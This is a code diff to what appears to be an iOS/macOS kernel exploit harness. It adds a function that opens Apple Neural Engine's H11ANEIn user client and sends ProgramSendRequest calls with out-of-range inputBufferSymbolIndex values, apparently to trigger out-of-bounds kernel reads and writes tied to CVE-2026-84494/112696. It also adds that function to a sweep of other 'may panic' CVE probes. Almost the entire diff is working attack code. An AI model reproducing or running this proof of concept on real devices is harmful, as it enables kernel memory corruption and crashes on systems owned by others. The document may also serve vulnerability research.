@@ -3691,6 +3691,173 @@ static void ane_hwx_probe(void)
     log_line("[i] anehwx: done\n");
 }
 
+// ===== CVE-2026-84494/112696: ANE SendRequest symbolIndex OOB =====
+// processInputBufferMappingInfo/OutputBufferMappingInfo trust
+// inputBufferSymbolIndex[] from H11ANEProgramRequestArgsStruct -> OOB
+// read x16 / write x0x200 into kernel tables (duper-cves PROVEN).
+// Direct path: H11ANEIn user client sel0 DeviceOpen + sel2
+// ProgramSendRequest (ANEDirectIn from weightBufs exploit).
+struct ANEDevInfo { uint64_t f[11]; };
+struct ANEReqArgs {
+    uint64_t programHandle;      // 0x00
+    uint64_t field_8;            // 0x08
+    uint32_t procedureId;        // 0x10
+    uint32_t field_14;
+    uint64_t field_18;
+    uint64_t field_20;
+    uint32_t total_InputBuffers; // 0x28
+    char     inputBufferSymbolIndex[256];   // 0x2c
+    uint32_t inputBufferSurfaceId[255];     // 0x12c
+    uint32_t total_OutputBuffers;           // 0x528
+    char     OutputBuffers[256];            // 0x52c
+    uint32_t outputBufferSurfaceId[255];    // 0x62c
+    uint32_t total_IntermediateBuffers;     // 0xa28
+    uint32_t IntermediateBufferSurfaceId[3];
+    uint64_t callBack;
+    uint64_t refCon;
+    char     field_A48[4];
+    uint32_t weightsBufferSurfaceId;
+    uint64_t EventsAddr;
+    uint64_t field_A58;
+};
+static IOSurfaceRef ane_mk_surface(uint32_t w, uint32_t h)
+{
+    NSDictionary *p = @{
+        (id)kIOSurfaceWidth: @(w), (id)kIOSurfaceHeight: @(h),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @0x42475241,
+    };
+    return IOSurfaceCreate((__bridge CFDictionaryRef)p);
+}
+static void ane_req_probe(void)
+{
+    log_line("[i] anereq: ANE SendRequest symbolIndex OOB start\n");
+    static void *ane_fw;
+    if (!ane_fw)
+        ane_fw = dlopen("/System/Library/PrivateFrameworks/"
+                        "AppleNeuralEngine.framework/AppleNeuralEngine",
+                        RTLD_NOW);
+    if (!ane_fw) { sum_line("anereq: fw dlopen fail"); return; }
+    Class ANEClient = NSClassFromString(@"_ANEClient");
+    Class ANEModel  = NSClassFromString(@"_ANEModel");
+    if (!ANEClient || !ANEModel) { sum_line("anereq: classes missing"); return; }
+
+    // stage + load hwx (same as anehwx baseline)
+    NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:
+                     @"ane_hwx.macho"];
+    NSString *res = [[NSBundle mainBundle] pathForResource:@"ane_hwx"
+                                                     ofType:@"bin"];
+    if (!res) { sum_line("anereq: resource missing"); return; }
+    NSData *orig = [NSData dataWithContentsOfFile:res];
+    if (!orig || orig.length < 0x1000) { sum_line("anereq: bad blob"); return; }
+    [orig writeToFile:tmp atomically:YES];
+    id anec = [ANEClient performSelector:@selector(sharedConnection)];
+    if (!anec) { sum_line("anereq: no sharedConnection"); return; }
+    NSURL *url = [NSURL fileURLWithPath:tmp];
+    id md = [ANEModel performSelector:@selector(modelAtURL:key:)
+                       withObject:url withObject:@""];
+    if (!md) { sum_line("anereq: modelAtURL nil"); return; }
+    NSMutableDictionary *opts = [NSMutableDictionary dictionary];
+    [opts setValue:tmp forKey:@"kANEFIsInMemoryModelTypeKey"];
+    NSError *err = nil;
+    ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+        anec, @selector(loadModel:options:qos:error:),
+        md, opts, 2, &err);
+    unsigned long long ph = [[md valueForKey:@"programHandle"]
+                             unsignedLongLongValue];
+    sum_line("anereq: load ok=%llu handle=%#llx err=%@",
+             ph != 0, ph, err.localizedDescription);
+    if (!ph) { log_line("[i] anereq: no programHandle, skip\n"); return; }
+
+    // surfaces
+    IOSurfaceRef inout = ane_mk_surface(0x4000, 0x4000);
+    IOSurfaceRef wsurf = ane_mk_surface(0x4000, 0x4000);
+    if (!inout || !wsurf) { sum_line("anereq: IOSurfaceCreate fail"); return; }
+    uint32_t inoutID = IOSurfaceGetID(inout);
+    uint32_t wID = IOSurfaceGetID(wsurf);
+    sum_line("anereq: surfaces inout=%u w=%u", inoutID, wID);
+
+    // open H11ANEIn user client type 1
+    io_service_t svc = IOServiceGetMatchingService(
+        kIOMainPortDefault,
+        IOServiceMatching("H11ANEIn"));
+    if (!svc) { sum_line("anereq: no H11ANEIn service"); return; }
+    io_connect_t conn = IO_OBJECT_NULL;
+    kern_return_t okr = IOServiceOpen(svc, mach_task_self(), 1, &conn);
+    IOObjectRelease(svc);
+    if (okr != KERN_SUCCESS || !conn) {
+        sum_line("anereq: IOServiceOpen kr=%#x", okr); return;
+    }
+    log_line("[i] anereq: H11ANEIn conn=%u open\n", conn);
+
+    // sel0 DeviceOpen: 88B struct in/out
+    struct ANEDevInfo din; memset(&din, 0, sizeof(din));
+    din.f[0] = ph;
+    uint8_t dinout[88]; memset(dinout, 0, sizeof(dinout));
+    size_t dosz = sizeof(dinout);
+    kern_return_t dkr = IOConnectCallStructMethod(conn, 0,
+        &din, sizeof(din), dinout, &dosz);
+    sum_line("anereq: DeviceOpen kr=%#x outsz=%zu", dkr, dosz);
+    log_line("[i] anereq: devopen out: %02x%02x%02x%02x %02x%02x%02x%02x\n",
+             dinout[0],dinout[1],dinout[2],dinout[3],
+             dinout[4],dinout[5],dinout[6],dinout[7]);
+
+    // wake port for async sel2
+    mach_port_t wake = MACH_PORT_NULL;
+    mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &wake);
+    mach_port_insert_right(mach_task_self(), wake, wake,
+                           MACH_MSG_TYPE_MAKE_SEND);
+
+    // request struct
+    struct ANEReqArgs *rq = calloc(1, sizeof(*rq));
+    rq->programHandle = ph;
+    rq->total_OutputBuffers = 1;
+    rq->outputBufferSurfaceId[0] = inoutID;
+    rq->weightsBufferSurfaceId = wID;
+    rq->total_InputBuffers = 2;
+    rq->inputBufferSurfaceId[0] = inoutID;
+    rq->inputBufferSurfaceId[1] = inoutID;
+    rq->inputBufferSymbolIndex[0] = 0;
+    rq->inputBufferSymbolIndex[1] = 1;
+
+    // struct input = {ptr, size} 16 bytes, selector 2 async
+    uint64_t sin[2] = { (uint64_t)rq, sizeof(*rq) };
+    kern_return_t skr = IOConnectCallAsyncMethod(conn, 2, wake,
+        NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+    sum_line("anereq: baseline SendRequest kr=%#x", skr);
+    usleep(200000);
+
+    // OOB sweep: symbolIndex beyond program symbol count
+    static const int idxs[] = { 2, 4, 8, 16, 32, 64, 100, 127, -1 };
+    static const int cnts[] = { 4, 8, 16, 64, 255 };
+    int sent = 0;
+    for (int ci = 0; ci < 5; ci++) {
+        for (int ii = 0; ii < 9; ii++) {
+            memset(rq, 0, sizeof(*rq));
+            rq->programHandle = ph;
+            rq->total_OutputBuffers = 1;
+            rq->outputBufferSurfaceId[0] = inoutID;
+            rq->weightsBufferSurfaceId = wID;
+            rq->total_InputBuffers = cnts[ci];
+            for (int k = 0; k < cnts[ci] && k < 255; k++) {
+                rq->inputBufferSurfaceId[k] = inoutID;
+                rq->inputBufferSymbolIndex[k] = (char)idxs[ii];
+            }
+            kern_return_t kr2 = IOConnectCallAsyncMethod(conn, 2, wake,
+                NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+            if (kr2 != skr && kr2 != 0)
+                log_line("[i] anereq: cnt=%d idx=%d kr=%#x\n",
+                         cnts[ci], idxs[ii], kr2);
+            sent++;
+        }
+        log_line("[i] anereq: sweep cnt=%d done sent=%d\n", cnts[ci], sent);
+    }
+    sum_line("anereq: sweep done sent=%d - PANIC=hit", sent);
+    free(rq);
+    IOServiceClose(conn);
+    log_line("[i] anereq: done\n");
+}
+
 // ===== CVE-2026-28819: Skywalk/AppleBCM packet_copy OOB write =====
 // Recon + selector sweep on IOSkywalkInterface / AppleBCMWLAN user clients.
 // The real trigger needs a crafted mbuf/pkt; first find what selectors
@@ -7976,6 +8143,7 @@ static void vmprot_probe(void)
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
         SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
         SWEEP_PHASE(ane_hwx_probe);     // 84494/112696 ANE mach-O symbolIndex OOB - may panic
+        SWEEP_PHASE(ane_req_probe);     // 84494/112696 SendRequest symbolIndex OOB (direct H11ANEIn) - may panic
         SWEEP_PHASE(skywalk_probe);     // 28819 IOSkywalk/BCM user-client recon+selmap - may panic
         SWEEP_PHASE(iohid_leak_probe);  // 28943 IOHID getProperty KVA leak (no panic)
         SWEEP_PHASE(hidfp_uaf_probe);   // 28992 FastPath sel2/sel1 lifecycle race - may panic
